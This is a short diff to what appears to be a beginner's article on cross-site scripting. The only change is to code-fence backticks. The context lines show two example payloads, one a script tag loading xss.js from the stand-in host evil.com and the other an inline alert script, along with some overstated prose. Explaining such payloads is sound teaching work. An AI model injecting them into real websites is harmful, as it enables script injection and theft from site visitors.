@@ -14,12 +14,10 @@ and if your website is not protected against these types of attacks, then the ha
 <script> tag
 a <script> tag can be extremelly dangerous, that means that the hacker could use a payload he wrote by himself, and use the <script> tag to attack your website with the script he wrote, if you know javascript, you'll know how easy it is, and how somebody with coding experience could make your website go down in less than 15 minutes
 
-```
-
+``
 <!-- External script -->
 <script src=http://evil.com/xss.js></script>
 <!-- Embedded script -->
 <script> alert("XSS"); </script>
-
-```
+``
 
